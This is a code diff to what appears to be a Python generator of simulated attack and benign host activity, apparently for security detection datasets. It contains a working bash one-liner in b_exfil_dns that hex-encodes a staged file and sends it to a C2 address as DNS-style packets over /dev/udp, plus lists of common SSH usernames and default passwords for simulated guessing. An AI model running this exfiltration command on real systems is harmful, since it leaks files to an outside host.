@@ -199,7 +199,10 @@ def b_exfil_slow(c):
 
 def b_exfil_dns(c):
     f = _staged_file(c)
-    return (f"bash -c 'for h in $(xxd -p -c 30 {f}); do echo \"$h.t.cdn-check.net\" > /dev/udp/{c.c2}/53; "
+    # od (coreutils) rather than xxd (vim-common), which minimal servers often lack: with xxd missing the
+    # loop ran zero times and exited 0, so the step was recorded as ok with nothing sent (4 such steps in real2/3)
+    return (f"bash -c 'for h in $(od -An -v -tx1 {f} | tr -d \" \\n\" | fold -w 60); do "
+            f"echo \"$h.t.cdn-check.net\" > /dev/udp/{c.c2}/53; "
             f"sleep 0.05; done'"), {}
 
 
@@ -552,7 +555,35 @@ def benign_plan(world: dict, rng: random.Random, duration_s: float, intensity: f
         prog = [(rng.choice(pool).format(app=world["app"]), round(rng.lognormvariate(0.2, 0.8), 2))
                 for _ in range(rng.randint(2, 12))]
         sessions.append({"t": round(rng.uniform(2, max(3, duration_s - 10)), 2), "user": u["name"], "program": prog})
-    return {"web_rps": round(rng.uniform(0.5, 4.0) * intensity, 2), "sessions": sessions, "intensity": round(intensity, 3)}
+    return {"web_rps": round(rng.uniform(0.5, 4.0) * intensity, 2), "sessions": sessions, "intensity": round(intensity, 3),
+            "ssh_noise": ssh_noise_plan(world, duration_s)}
+
+
+SCAN_USERS = ["root", "admin", "ubuntu", "test", "user", "oracle", "postgres", "git", "deploy", "pi", "ftpuser",
+              "support", "guest", "minecraft", "hadoop", "debian", "centos", "ec2-user", "steam", "nagios"]
+SCAN_PASSWORDS = ["123456", "password", "admin", "root", "12345678", "qwerty", "1234", "test", "ubuntu",
+                  "P@ssw0rd", "admin123", "changeme", "toor", "raspberry", "111111", "default"]
+
+
+def ssh_noise_plan(world: dict, duration_s: float) -> list[dict]:
+    """Internet background noise against sshd, the dominant source of benign-labelled sshd activity on
+    exposed hosts: version scanners (connect, read the banner, send a client banner, drop) and password
+    guessers (common names, sometimes a real user name). Benign: nothing is ever compromised by it.
+    Drawn from its own stream so the rest of the plan for a seed is unchanged."""
+    r = random.Random(int(world.get("seed", 0)) ^ 0xB4F)
+    if r.random() < 0.35:
+        return []
+    out = []
+    for _ in range(r.randint(1, 4)):
+        oct_ = [o for o in r.choice(["45", "61", "103", "118", "141.98", "180", "193", "218"]).split(".")]
+        src = ".".join(oct_ + [str(r.randint(1, 254)) for _ in range(4 - len(oct_))])
+        kind = r.choice(["banner", "password", "password"])
+        n = 1 if kind == "banner" else r.randint(3, 30)
+        users = [r.choice(SCAN_USERS) if r.random() > 0.1 else r.choice(world["users"])["name"] for _ in range(n)]
+        out.append({"t": round(r.uniform(1, max(2, duration_s - 8)), 2), "src": src, "kind": kind,
+                    "attempts": [[u, r.choice(SCAN_PASSWORDS)] for u in users],
+                    "gap_s": round(r.choice([0.05, 0.3, 1.0, 2.5]), 2), "parallel": r.choice([1, 1, 2, 4])})
+    return out
 
 
 def episode_plan(world: dict, seed: int, duration_s: float = 45.0, attack_prob: float = 0.6,
